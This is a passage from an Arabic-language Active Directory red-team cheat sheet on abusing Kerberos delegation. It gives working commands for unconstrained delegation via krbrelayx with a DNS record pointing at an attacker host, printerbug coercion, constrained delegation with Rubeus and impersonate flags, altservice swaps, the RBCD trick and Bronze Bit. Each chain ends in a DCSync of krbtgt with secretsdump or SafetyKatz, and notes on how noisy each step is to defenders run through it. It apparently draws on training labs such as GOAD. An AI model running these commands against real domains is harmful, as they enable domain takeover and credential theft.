+<span class="c"># <bdi dir="rtl">DCSync بتذكرة الـ DC$</bdi></span>
+secretsdump.py -k -no-pass SEVENKINGDOMS.LOCAL/'KINGSLANDING$'@KINGSLANDING
+secretsdump.py -k -no-pass -just-dc dc.domain.local</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> Rubeus/mimikatz بيستخدموا <strong><code>.kirbi</code></strong>‏،‏ و impacket بيستخدم <strong><code>.ccache</code></strong> — <code>ticketConverter.py</code> بيحوّل في الاتجاهين‏.‏</p>
+<h3 id="AD-Kerberos-Delegation-s11">1.6 Unconstrained على <strong>User Account</strong> (krbrelayx) <a class="anchor" href="#AD-Kerberos-Delegation-s11" aria-label="لينك القسم ده">#</a></h3>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/dirkjanm/krbrelayx"><svg aria-hidden="true"><use href="#i-git"/></svg>dirkjanm/krbrelayx</a></p>
+<p class="k k-note"><strong>الفكرة‏:‏</strong> لو الـ Unconstrained مش على جهاز‏،‏ على <strong>يوزر خدمة</strong> (زي <code>sqlserv</code>) — مفيش جهاز تشغّل عليه Rubeus‏.‏ الحل‏:‏ تخلّي <strong>جهازك إنت</strong> &quot;يبقى&quot; الخدمة دي‏:‏ تضيف <strong>SPN</strong> لليوزر بيشاور على hostname بتاعك‏،‏ وتعمل <strong>DNS record</strong> للـ hostname ده بالـ IP بتاعك‏،‏ وتشغّل <strong>krbrelayx</strong> بمفتاح اليوزر عشان يفك التذاكر ويطلّع الـ TGT‏.‏</p>
+<figure><img src="images/diag-unconstrained-user.png" alt="Unconstrained على user account – krbrelayx" width="1500" height="779" loading="lazy" decoding="async"><figcaption>(1) <code>addspn.py</code> يضيف <code>HOST/attacker...</code> لليوزر ‏←‏ (2) <code>dnstool.py</code> يعمل A record بالـ IP بتاعك ‏←‏ (3) krbrelayx بمفتاح اليوزر ‏←‏ (4) Coercion للـ DC ‏←‏ (5) الـ DC بيبعت AP-REQ فيه الـ TGT المحوَّل ‏←‏ (6) krbrelayx بيفكه ويحفظ <strong>TGT الـ DC$</strong> ‏←‏ (7) DCSync‏.‏</figcaption></figure>
+<p><strong>المتطلبات‏:‏</strong> باسورد (أو NT hash) اليوزر اللي عليه Unconstrained‏،‏ + صلاحية <strong>كتابة الـ SPN</strong> بتاعه (ده نفسه‏،‏ أو Account Operators‏،‏ أو OU delegation)‏،‏ + إن أي domain user يقدر يضيف DNS records (الافتراضي)‏.‏</p>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">1) SPN على اليوزر بيشاور على hostname بتاعك</bdi></span>
+addspn.py -u 'DOMAIN\user' -p '&lt;password&gt;' -t sqlserv -s HOST/attacker.domain.local dc.domain.local
+<span class="c"># <bdi dir="rtl">2) DNS record للـ hostname ده (استنى ~3 دقايق لحد ما يتحل)</bdi></span>
+dnstool.py -u 'DOMAIN\user' -p '&lt;password&gt;' -r attacker.domain.local -d &lt;attacker_IP&gt; --action add dc.domain.local
+nslookup attacker.domain.local
+<span class="c"># <bdi dir="rtl">3) شغّل krbrelayx بمفتاح اليوزر (salt = REALM + sAMAccountName بحروفه)</bdi></span>
+krbrelayx.py --krbsalt DOMAIN.LOCALsqlserv --krbpass '&lt;password&gt;'
+<span class="c">#   <bdi dir="rtl">أو: krbrelayx.py -hashes :&lt;NThash&gt;     |   krbrelayx.py -aesKey &lt;AES256&gt;</bdi></span>
+<span class="c"># <bdi dir="rtl">4) أجبر الـ DC يتصل بـ attacker.domain.local</bdi></span>
+printerbug.py 'domain.local/user:&lt;password&gt;'@dc.domain.local attacker.domain.local
+<span class="c"># <bdi dir="rtl">5) الـ TGT اتحفظ كـ ccache <i>←</i> DCSync</bdi></span>
+export KRB5CCNAME='DC$@DOMAIN.LOCAL_krbtgt@DOMAIN.LOCAL.ccache'
+secretsdump.py -k -no-pass -just-dc dc.domain.local</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong></p>
+<ul>
+<li><strong>الـ salt‏:‏</strong> لليوزر = <code>REALM</code> + الـ <code>sAMAccountName</code> (case-sensitive)‏،‏ ولحساب جهاز = <code>REALM</code> + <code>host</code> + الـ FQDN بالـ lowercase‏.‏ تذاكر اليوزرز غالبًا RC4 (NT hash)‏،‏ والأجهزة AES256‏.‏</li>
+<li>لو الـ Unconstrained على <strong>جهاز</strong> إنت مش أدمن عليه بس معاك مفتاحه‏:‏ <code>addspn.py</code> العادي بيفشل (الـ Validated write بيسمح بـ SPNs بتطابق الـ hostname بس) ‏←‏ استخدم <strong><code>--additional</code></strong> (بيكتب في <code>msDS-AdditionalDnsHostName</code>)‏.‏</li>
+<li>krbrelayx يقدر كمان يعمل <strong>relay</strong> للـ LDAP (<code>-t ldap://dc --escalate-user &lt;user&gt;</code>) بدل ما يحفظ التذكرة‏.‏</li>
+</ul>
+<blockquote>
+<p class="k k-lab"><strong>سيناريو (dirkjanm – Relaying Kerberos)‏:‏</strong> يوزر <code>helpdesk</code> عنده صلاحيات على OU فيها حساب الخدمة <strong><code>sqlserv</code></strong> (عليه Unconstrained) ‏←‏ <code>addspn.py -t sqlserv -s http/evil.internal.corp</code> + <code>dnstool.py -r evil.internal.corp</code> ‏←‏ <code>krbrelayx.py --krbsalt INTERNAL.CORPsqlserv --krbpass &lt;password&gt;</code> ‏←‏ Coercion للـ DC ‏←‏ <strong>TGT الـ DC</strong> ‏←‏ DCSync‏.‏</p>
+</blockquote>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig med" role="img" aria-label="متوسط"></span> / <span class="sig high" role="img" aria-label="صاخب"></span> تعديل SPN (Event 5136) + DNS record جديد + coercion — كله بيتسجّل‏.‏</p>
+<h2 id="AD-Kerberos-Delegation-s12"><span class="num">2‏.‏</span> Constrained Delegation <a class="anchor" href="#AD-Kerberos-Delegation-s12" aria-label="لينك القسم ده">#</a></h2>
+<h3 id="AD-Kerberos-Delegation-s13">الفكرة <a class="anchor" href="#AD-Kerberos-Delegation-s13" aria-label="لينك القسم ده">#</a></h3>
+<ul>
+<li>بيسمح للـ first hop يوصل <strong>لخدمات محددة بس</strong> على <strong>أجهزة محددة</strong> باسم اليوزر (قائمة SPNs في <strong><code>msDS-AllowedToDelegateTo</code></strong>)‏.‏</li>
+<li><strong>Protocol Transition</strong> (<code>TRUSTED_TO_AUTH_FOR_DELEGATION</code> = &quot;Use any authentication protocol&quot;)‏:‏ لما اليوزر يدخل <strong>من غير Kerberos</strong> (NTLM / forms...)‏،‏ الخدمة لسه تقدر تحوّل الطلب لـ Kerberos‏.‏</li>
+<li>الانتحال بيتم بامتداد <strong>S4U (Service for User)</strong>‏:‏<ul>
+<li><strong>S4U2Self‏:‏</strong> الخدمة بتاخد <strong>TGS لنفسها</strong> باسم أي يوزر — <strong>باسمه بس‏،‏ من غير باسورده</strong>‏.‏ التذكرة دي <strong>forwardable</strong> بس لو الفلاج <code>TRUSTED_TO_AUTH_FOR_DELEGATION</code> موجود‏.‏</li>
+<li><strong>S4U2Proxy‏:‏</strong> الخدمة بتقدّم التذكرة دي وتاخد <strong>TGS لخدمة تانية</strong> باسم اليوزر — الخدمات المسموحة = اللي في <code>msDS-AllowedToDelegateTo</code>‏.‏</li>
+</ul>
+</li>
+</ul>
+<p class="k k-target"><strong>الاستغلال‏:‏</strong> لو معاك <strong>حساب الخدمة</strong> (باسورده أو الـ hash أو الـ AES‏،‏ أو حتى <strong>code execution</strong> بيه)‏،‏ تقدر توصل للخدمات اللي في <code>msDS-AllowedToDelegateTo</code> <strong>كأي يوزر</strong> (حتى Domain Admin)‏.‏</p>
+<h3 id="AD-Kerberos-Delegation-s14">2.1 Enumeration <a class="anchor" href="#AD-Kerberos-Delegation-s14" aria-label="لينك القسم ده">#</a></h3>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">PowerView – يوزرز وأجهزة عليهم Constrained</bdi></span>
+Get-DomainUser -TrustedToAuth | select samaccountname,msds-allowedtodelegateto,useraccountcontrol
+Get-DomainComputer -TrustedToAuth | select samaccountname,msds-allowedtodelegateto,useraccountcontrol
+
+<span class="c"># <bdi dir="rtl">AD Module (بيجيب الاتنين: مع وبدون protocol transition)</bdi></span>
+Get-ADObject -Filter {msDS-AllowedToDelegateTo -ne &quot;$null&quot;} -Properties msDS-AllowedToDelegateTo,TrustedToAuthForDelegation</code></pre></div>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig low" role="img" aria-label="هادي"></span> LDAP عادي‏.‏</p>
+<h3 id="AD-Kerberos-Delegation-s15">2.2 مع Protocol Transition — معاك الـ hash / AES <a class="anchor" href="#AD-Kerberos-Delegation-s15" aria-label="لينك القسم ده">#</a></h3>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">TGT + S4U2Self + S4U2Proxy في أمر واحد</bdi></span>
+Rubeus.exe s4u /user:websvc /aes256:&lt;AES256&gt; /impersonateuser:Administrator /msdsspn:&quot;CIFS/dcorp-mssql.dollarcorp.moneycorp.LOCAL&quot; /ptt
+
+<span class="c"># <bdi dir="rtl">أو على خطوتين: TGT الأول، وبعدين s4u بيه</bdi></span>
+Rubeus.exe asktgt /user:websvc /domain:dollarcorp.moneycorp.local /aes256:&lt;AES256&gt; /nowrap
+Rubeus.exe s4u /ticket:&lt;base64 TGT&gt; /impersonateuser:Administrator /msdsspn:&quot;CIFS/dcorp-mssql.dollarcorp.moneycorp.LOCAL&quot; /ptt
+
+klist
+dir \\dcorp-mssql.dollarcorp.moneycorp.local\c$</code></pre></div>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">Linux (impacket)</bdi></span>
+getST.py -spn 'CIFS/winterfell' -impersonate Administrator -dc-ip &lt;DC_IP&gt; 'north.sevenkingdoms.local/jon.snow:&lt;password&gt;'
+export KRB5CCNAME=Administrator@CIFS_winterfell@NORTH.SEVENKINGDOMS.LOCAL.ccache
+smbclient.py -k -no-pass north.sevenkingdoms.local/Administrator@winterfell</code></pre></div>
+<h3 id="AD-Kerberos-Delegation-s16">2.3 مع Protocol Transition — <strong>مفيش</strong> hash (بس code execution كحساب الخدمة) <a class="anchor" href="#AD-Kerberos-Delegation-s16" aria-label="لينك القسم ده">#</a></h3>
+<p class="k k-note"><strong>الفكرة‏:‏</strong> لو إنت شغّال <strong>كـ</strong> حساب الخدمة (مثلًا shell من الـ web app اللي شغال بيه) ومعاكش باسورده‏،‏ <strong><code>tgtdeleg</code></strong> بيستغل GSS-API ويطلّعلك <strong>TGT صالح (بالـ session key)</strong> لليوزر الحالي <strong>من غير elevation</strong> — وبعدين <code>s4u</code> بيه‏.‏</p>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>Rubeus.exe tgtdeleg /nowrap
+Rubeus.exe s4u /ticket:&lt;TGT from tgtdeleg&gt; /impersonateuser:Administrator /msdsspn:&quot;CIFS/dcorp-mssql.dollarcorp.moneycorp.LOCAL&quot; /ptt</code></pre></div>
+<h3 id="AD-Kerberos-Delegation-s17">2.4 الحيلة الكبيرة‏:‏ <code>/altservice</code> (الـ SPN مش متشفّر) <a class="anchor" href="#AD-Kerberos-Delegation-s17" aria-label="لينك القسم ده">#</a></h3>
+<p class="k k-note"><strong>الفكرة‏:‏</strong> اسم الخدمة (<code>sname</code>) جوه الـ TGS <strong>برّه الجزء المتشفّر</strong> ‏←‏ تقدر تطلب تذكرة لخدمة مسموحة (زي <code>TIME</code>) وتغيّر اسمها لأي خدمة تانية <strong>على نفس الجهاز</strong> (كلهم متشفرين بنفس مفتاح حساب الجهاز)‏.‏</p>
+<div class="table" tabindex="0"><table><thead><tr>
+<th>الخدمة (SPN)</th>
+<th>بتديك إيه</th>
+</tr>
+</thead><tbody><tr>
+<td><strong>CIFS</strong></td>
+<td>الـ file shares (<code>dir \\host\c$</code>)‏،‏ ومع <strong>HOST</strong> ‏←‏ PsExec</td>
+</tr>
+<tr>
+<td><strong>HOST</strong></td>
+<td>Scheduled Tasks‏،‏ PsExec (مع CIFS)‏،‏ WMI (مع <strong>RPCSS</strong>)</td>
+</tr>
+<tr>
+<td><strong>HTTP</strong></td>
+<td><strong>WinRM / PowerShell Remoting</strong> (<code>winrs</code>, <code>Enter-PSSession</code>)</td>
+</tr>
+<tr>
+<td><strong>LDAP</strong></td>
+<td>على DC ‏←‏ <strong>DCSync</strong> 👑</td>
+</tr>
+<tr>
+<td><strong>MSSQLSvc</strong></td>
+<td><strong>sysadmin</strong> على الـ SQL Server</td>
+</tr>
+<tr>
+<td><strong>RPCSS</strong></td>
+<td>WMI (مع HOST)</td>
+</tr>
+</tbody></table></div>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">الـ delegation لـ TIME على الـ DC <i>←</i> نغيّرها لـ LDAP <i>←</i> DCSync</bdi></span>
+Rubeus.exe s4u /user:dcorp-adminsrv$ /aes256:&lt;AES256&gt; /impersonateuser:Administrator /msdsspn:time/dcorp-dc.dollarcorp.moneycorp.LOCAL /altservice:ldap /ptt
+SafetyKatz.exe &quot;lsadump::dcsync /user:dcorp\krbtgt&quot; &quot;exit&quot;
+
+<span class="c"># <bdi dir="rtl">أكتر من خدمة مرة واحدة</bdi></span>
+Rubeus.exe s4u /ticket:&lt;ticket&gt; /impersonateuser:Administrator /msdsspn:cifs/pdc /altservice:HTTP,HOST,CIFS /domain:wargrey.mon /dc:pdc.wargrey.mon /ptt</code></pre></div>
+<p class="k k-tip"><strong>انتحل حساب الـ DC نفسه للـ DCSync‏:‏</strong> لو الـ Administrator في <strong>Protected Users</strong> أو &quot;sensitive&quot; (الـ S4U هيفشل)‏،‏ انتحل <strong>حساب جهاز الـ DC</strong> (<code>DC$</code>) — حسابات الأجهزة نادرًا ما تكون محمية‏،‏ وعندها صلاحيات Replication‏:‏</p>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>Rubeus.exe s4u /user:jon.snow /aes256:&lt;AES256&gt; /impersonateuser:winterfell$ /msdsspn:CIFS/winterfell.north.sevenkingdoms.local /altservice:ldap /createnetonly:C:\Windows\System32\cmd.exe /show /ptt
+SafetyKatz.exe &quot;lsadump::dcsync /user:north\krbtgt&quot; &quot;exit&quot;</code></pre></div>
+<blockquote>
+<p class="k k-lab"><strong>سيناريو من GOAD‏:‏ <code>jon.snow</code> ‏←‏ <code>CIFS/winterfell</code></strong><br>
+<code>jon.snow</code> عليه Constrained <strong>مع protocol transition</strong> لـ <code>CIFS/winterfell</code> (DC الـ north) ‏←‏ <code>Rubeus asktgt /user:jon.snow /rc4:&lt;hash&gt;</code> ‏←‏ <code>s4u /impersonateuser:administrator /msdsspn:CIFS/winterfell /ptt</code> ‏←‏ أو بـ <code>/impersonateuser:winterfell$ /altservice:ldap</code> ‏←‏ DCSync لـ <code>north.sevenkingdoms.local</code>‏.‏</p>
+</blockquote>
+<h3 id="AD-Kerberos-Delegation-s18">2.5 من غير Protocol Transition (&quot;Kerberos only&quot;) — حيلة RBCD <a class="anchor" href="#AD-Kerberos-Delegation-s18" aria-label="لينك القسم ده">#</a></h3>
+<p class="k k-note"><strong>المشكلة‏:‏</strong> من غير <code>TRUSTED_TO_AUTH_FOR_DELEGATION</code>‏،‏ تذكرة الـ <strong>S4U2Self</strong> بتاعة الخدمة <strong>مش forwardable</strong> ‏←‏ الـ S4U2Proxy بيرفضها (<code>KDC_ERR_BADOPTION</code>) ‏←‏ <code>Rubeus s4u</code> العادي <strong>بيفشل</strong>‏.‏</p>
+<p class="k k-note"><strong>الحل (Elad Shamir – Wagging the Dog)‏:‏</strong> مخرجات <strong>RBCD</strong> دايمًا <strong>forwardable</strong> (حتى لو تذكرة الـ S4U2Self مكانتش)‏.‏ فبنعمل RBCD <strong>على حساب الخدمة نفسه</strong> (SVC_B) من حساب إحنا متحكمين فيه (FAKE$) ‏←‏ ناخد تذكرة forwardable لـ SVC_B ‏←‏ نستخدمها كـ <strong>additional ticket</strong> في الـ S4U2Proxy العادي بتاع SVC_B‏.‏</p>
+<figure><img src="images/diag-constrained-kerbonly.png" alt="Constrained Kerberos-only – حيلة RBCD" width="1500" height="738" loading="lazy" decoding="async"><figcaption>(1) RBCD على SVC_B يسمح لـ FAKE$ ‏←‏ (2-3) FAKE$ بياخد <strong>TGS forwardable</strong> لـ Administrator على SVC_B ‏←‏ (4) SVC_B بيعمل S4U2Proxy بالتذكرة دي للهدف في <code>msDS-AllowedToDelegateTo</code> ‏←‏ (5-6) تذكرة Administrator للهدف + <code>altservice</code>‏.‏</figcaption></figure>
+<p><strong>المتطلبات‏:‏</strong> مفاتيح <strong>SVC_B</strong> (حساب الـ Constrained) + <strong>Write</strong> على SVC_B (عشان تعمل RBCD عليه) + حساب تاني بـ SPN أو <code>$</code> (FAKE$)‏.‏</p>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">GOAD: castelblack$ عليه Constrained (Kerberos only) لـ HTTP/winterfell</bdi></span>
+addcomputer.py -computer-name 'rbcd_const$' -computer-pass '&lt;pass&gt;' -dc-ip &lt;DC_IP&gt; 'north.sevenkingdoms.local/&lt;user&gt;:&lt;password&gt;'
+rbcd.py -delegate-from 'rbcd_const$' -delegate-to 'castelblack$' -dc-ip &lt;DC_IP&gt; -action write 'north.sevenkingdoms.local/&lt;user&gt;:&lt;password&gt;'
+<span class="c"># <bdi dir="rtl">(1) FAKE$ <i>→</i> تذكرة forwardable لـ administrator على castelblack</bdi></span>
+getST.py -spn 'host/castelblack' -impersonate administrator -dc-ip &lt;DC_IP&gt; 'north.sevenkingdoms.local/rbcd_const$:&lt;pass&gt;'
+<span class="c"># <bdi dir="rtl">(2) castelblack$ <i>→</i> S4U2Proxy بالتذكرة دي كـ additional ticket + altservice</bdi></span>
+getST.py -spn 'http/winterfell' -impersonate administrator -altservice 'cifs/winterfell' -additional-ticket administrator@host_castelblack@NORTH.SEVENKINGDOMS.LOCAL.ccache -hashes :&lt;castelblack$ NT&gt; -dc-ip &lt;DC_IP&gt; 'north.sevenkingdoms.local/castelblack$'
+export KRB5CCNAME=administrator@cifs_winterfell@NORTH.SEVENKINGDOMS.LOCAL.ccache
+wmiexec.py -k -no-pass north.sevenkingdoms.local/administrator@winterfell</code></pre></div>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">نفس الفكرة بـ Rubeus: /tgs بيدّي التذكرة الـ forwardable للـ S4U2Proxy</bdi></span>
+Rubeus.exe s4u /user:rbcd_const$ /rc4:&lt;hash&gt; /impersonateuser:administrator /msdsspn:host/castelblack /nowrap
+Rubeus.exe s4u /user:castelblack$ /aes256:&lt;AES256&gt; /tgs:&lt;ticket from previous step&gt; /msdsspn:http/winterfell /altservice:cifs /ptt</code></pre></div>
+<p class="k k-warn"><strong>ملاحظات‏:‏</strong></p>
+<ul>
+<li>النسخة &quot;<strong>self-RBCD</strong>&quot; (إن SVC_B يعمل RBCD لنفسه‏،‏ لأن حسابات الأجهزة تقدر تكتب الـ attribute بتاعها) <strong>اتقفلت</strong> من مايكروسوفت تقريبًا أغسطس/سبتمبر 2022 — لازم حساب <strong>تاني</strong> (FAKE$)‏.‏</li>
+<li>الـ Constrained الكلاسيكي ليه أولوية على RBCD <strong>على نفس الحساب</strong>‏.‏</li>
+</ul>
+<h3 id="AD-Kerberos-Delegation-s19">2.6 Bronze Bit (CVE-2020-17049) — للمعرفة <a class="anchor" href="#AD-Kerberos-Delegation-s19" aria-label="لينك القسم ده">#</a></h3>
+<p class="k k-note"><strong>الفكرة‏:‏</strong> الفلاج <strong>Forwardable</strong> جوه تذكرة الـ S4U2Self متشفّر بمفتاح الخدمة <strong>بس مش متغطّي بتوقيع الـ PAC</strong> ‏←‏ لو معاك <strong>المفتاح الأصلي</strong> للخدمة‏،‏ تفك التذكرة‏،‏ تقلب الفلاج لـ 1‏،‏ وتشفّرها تاني ‏←‏ بتعدّي <strong>Kerberos-only</strong> و <strong>Protected Users / sensitive</strong>‏.‏</p>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>Rubeus.exe s4u /user:svc /aes256:&lt;AES256&gt; /impersonateuser:Administrator /msdsspn:cifs/target /bronzebit /ptt</code></pre></div>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>getST.py -spn cifs/target -impersonate Administrator -force-forwardable -hashes :&lt;NT&gt; 'domain/svc'</code></pre></div>
+<p class="k k-warn"><strong>اتقفل</strong> في تحديثات نوفمبر/ديسمبر 2020 (KB4598347‏،‏ توقيع جديد للتذكرة في MS-PAC) — بيشتغل بس على DCs قديمة مش متحدّثة‏.‏</p>
+<h3 id="AD-Kerberos-Delegation-s20">2.7 S4U2Self لنفسك وعبر الدومينات (للمعرفة) <a class="anchor" href="#AD-Kerberos-Delegation-s20" aria-label="لينك القسم ده">#</a></h3>
+<ul>
+<li><strong><code>/self</code>‏:‏</strong> لو معاك مفاتيح <strong>حساب جهاز</strong>‏،‏ S4U2Self لوحدها بتدّيك تذكرة لأي يوزر (حتى لو Protected Users) <strong>للجهاز ده نفسه</strong> ‏←‏ مع <code>/altservice:host/&lt;machine&gt;</code> أو <code>cifs/&lt;machine&gt;</code> تبقى <strong>أدمن على الجهاز</strong> (مفيد بعد Shadow Credentials على جهاز)‏.‏</li>
+<li><strong>S4U2Self referral عبر الدومينات‏:‏</strong> بالـ trust key بس‏،‏ Rubeus بيعتبر التذكرة المدّية <code>/ticket</code> كـ referral‏:‏</li>
+</ul>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>Rubeus.exe s4u /self /targetdomain:internal.zeroday.lab /dc:idc1.internal.zeroday.lab /impersonateuser:external.admin /domain:external.zeroday.lab /altservice:host/isql1.internal.zeroday.lab /nowrap /ticket:C:\temp\s4u2self-referral.kirbi</code></pre></div>
+<p class="k k-opsec"><strong>OPSEC (Constrained كله)‏:‏</strong> <span class="sig med" role="img" aria-label="متوسط"></span> الـ S4U بيتسجّل كـ <strong>4769</strong> (S4U2Self‏:‏ الحساب = الخدمة‏،‏ S4U2Proxy‏:‏ حقل Transited Services مش فاضي)‏.‏ MDI بيراقب الـ S4U الغريب‏.‏ DCSync بعدها <span class="sig high" role="img" aria-label="صاخب"></span>‏.‏</p>
+<h2 id="AD-Kerberos-Delegation-s21"><span class="num">3‏.‏</span> Resource-Based Constrained Delegation (RBCD) <a class="anchor" href="#AD-Kerberos-Delegation-s21" aria-label="لينك القسم ده">#</a></h2>
+<h3 id="AD-Kerberos-Delegation-s22">الفكرة <a class="anchor" href="#AD-Kerberos-Delegation-s22" aria-label="لينك القسم ده">#</a></h3>
+<ul>
+<li><strong>في Unconstrained و Constrained‏:‏</strong> الـ front-end <strong>بيتقاله</strong> يقدر يعمل delegation لإيه‏.‏</li>
+<li><strong>في RBCD‏:‏</strong> الـ resource (الجهاز) <strong>بيحدد هو</strong> بيثق في مين‏.‏</li>
+<li>RBCD زي Constrained في الفكرة‏،‏ بس <strong>التنفيذ مختلف</strong> — والأهم إنه محتاج <strong>Write</strong> بس‏،‏ مش DA‏.‏</li>
+<li>مفيش GUI ليه في ADUC — بيتظبط بـ PowerShell / LDAP بس‏.‏</li>
+</ul>
+<figure><img src="images/diag-rbcd-flow.png" alt="RBCD – التدفّق العام" width="1500" height="846" loading="lazy" decoding="async"><figcaption>(1) بتكتب SID حساب إنت متحكم فيه (SVC$) في <code>msDS-AllowedToActOnBehalfOfOtherIdentity</code> بتاع الهدف ‏←‏ (2-3) TGT لـ SVC$ ‏←‏ (4-5) <strong>S4U2Self</strong> كـ Administrator ‏←‏ (6) <strong>S4U2Proxy</strong> والـ KDC بيتأكد إن SVC$ في الـ attribute ‏←‏ (7) TGS لـ Administrator على الهدف ‏←‏ (8) Pass-the-Ticket‏.‏</figcaption></figure>
+<p><strong>🎯 المتطلبات (حاجتين بس)‏:‏</strong></p>
+<ol>
+<li><strong>Write</strong> على الـ object المستهدف‏:‏ <code>GenericWrite</code> أو <code>GenericAll</code> أو <code>WriteProperty</code> (على الـ attribute ده أو كل الـ attributes) أو <code>WriteDACL</code> / <code>Owner</code> (تدّي نفسك الصلاحية الأول)‏.‏</li>
+<li><strong>مفتاح Kerberos لحساب واحد</strong> ينفع يكون الـ delegating principal (SVC$) — شوف <strong>الحالات A-E</strong> تحت‏.‏</li>
+</ol>
+<ul>
+<li>الـ DC لازم يكون <strong>Server 2012</strong> أو أحدث‏.‏</li>
+</ul>
+<h3 id="AD-Kerberos-Delegation-s23">3.1 Enumeration <a class="anchor" href="#AD-Kerberos-Delegation-s23" aria-label="لينك القسم ده">#</a></h3>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">كل الأجهزة اللي اليوزر الحالي عنده صلاحيات عليها (PowerView)</bdi></span>
+Get-DomainComputer | Get-ObjectAcl -ResolveGUIDs | Foreach-Object {$_ | Add-Member -NotePropertyName Identity -NotePropertyValue (ConvertFrom-SID $_.SecurityIdentifier.value) -Force; $_} | Foreach-Object {if ($_.Identity -eq $(&quot;$env:UserDomain\$env:Username&quot;)) {$_}}
+
+<span class="c"># <bdi dir="rtl">أو ليوزر معيّن إنت متحكم فيه</bdi></span>
+Find-InterestingDomainAcl -ResolveGUIDs | ?{$_.IdentityReferenceName -match 'ciadmin'}
+
+<span class="c"># <bdi dir="rtl">الأجهزة اللي عليها RBCD مظبوط حاليًا</bdi></span>
+Get-DomainComputer -Properties DNSHostName,msDS-AllowedToActOnBehalfOfOtherIdentity | ?{$_.'msDS-AllowedToActOnBehalfOfOtherIdentity' -ne $null}
+Get-DomainRBCD                                                                   <span class="c"> # <bdi dir="ltr">PowerView dev</bdi></span>
+Get-ADComputer -Filter * -Properties PrincipalsAllowedToDelegateToAccount | ?{$_.PrincipalsAllowedToDelegateToAccount}
+
+<span class="c"># <bdi dir="rtl">الـ MachineAccountQuota (كام جهاز يقدر أي يوزر يضيف – الافتراضي 10)</bdi></span>
+Get-ADObject (Get-ADDomain).DistinguishedName -Properties ms-DS-MachineAccountQuota</code></pre></div>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">Linux</bdi></span>
+rbcd.py -delegate-to 'TARGET$' -dc-ip &lt;DC_IP&gt; -action read 'domain.local/user:&lt;password&gt;'
+nxc ldap &lt;DC_IP&gt; -d domain.local -u user -p '&lt;password&gt;' -M maq</code></pre></div>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">BloodHound: edges زي GenericWrite / GenericAll / WriteAccountRestrictions على Computer</bdi></span>
+MATCH p=(u)-[:GenericWrite|GenericAll|WriteAccountRestrictions|AllowedToAct]-&gt;(c:Computer) RETURN p</code></pre></div>
+<h3 id="AD-Kerberos-Delegation-s24">3.2 كل الحالات‏:‏ مين ينفع يكون الـ Delegating Principal؟ <a class="anchor" href="#AD-Kerberos-Delegation-s24" aria-label="لينك القسم ده">#</a></h3>
+<figure><img src="images/diag-rbcd-cases.png" alt="RBCD – الحالات" width="1500" height="641" loading="lazy" decoding="async"><figcaption>الـ KDC لازم يعرف يطلّع تذكرة لـ SVC$ في الـ S4U2Self ‏←‏ يعني SVC$ لازم يكون عنده <strong>SPN</strong> أو اسمه <strong>بينتهي بـ <code>$</code></strong> (أي computer / gMSA)‏.‏ لو يوزر عادي من غير SPN ‏←‏ حيلة <strong>SPN-less</strong>‏.‏</figcaption></figure>
+<div class="table" tabindex="0"><table><thead><tr>
+<th>الحالة</th>
+<th>إنت متحكم في إيه</th>
+<th>إزاي تجيب المفتاح</th>
+<th>ملاحظات</th>
+</tr>
+</thead><tbody><tr>
+<td><strong>A</strong></td>
+<td>جهاز إنت <strong>أدمن</strong> عليه</td>
+<td><code>sekurlsa::ekeys</code> ‏←‏ AES256 لـ <code>HOST$</code></td>
+<td>الأسهل والأهدى</td>
+</tr>
+<tr>
+<td><strong>B</strong></td>
+<td><strong>جهاز جديد</strong> (MAQ = 10)</td>
+<td>إنت اللي حطيت الباسورد</td>
+<td>محتاج MAQ &gt; 0‏،‏ إنشاء جهاز <span class="sig high" role="img" aria-label="صاخب"></span></td>
+</tr>
+<tr>
+<td><strong>C</strong></td>
+<td><strong>يوزر عنده SPN</strong></td>
+<td>Kerberoast + crack‏،‏ dump‏،‏ Shadow Credentials</td>
+<td>زي A بالظبط</td>
+</tr>
+<tr>
+<td><strong>D</strong></td>
+<td><strong>يوزر من غير SPN</strong></td>
+<td>باسورده / NT hash</td>
+<td>ضيف SPN لو تقدر‏،‏ وإلا <strong>SPN-less</strong> (بيبوّظ الحساب)</td>
+</tr>
+<tr>
+<td><strong>E</strong></td>
+<td><strong>gMSA</strong></td>
+<td>تقرا <code>msDS-ManagedPassword</code></td>
+<td>اسمه بينتهي بـ <code>$</code> ‏←‏ S4U2Self شغال</td>
+</tr>
+</tbody></table></div>
+<h3 id="AD-Kerberos-Delegation-s25">3.3 الحالة A‏:‏ جهاز إنت أدمن عليه <a class="anchor" href="#AD-Kerberos-Delegation-s25" aria-label="لينك القسم ده">#</a></h3>
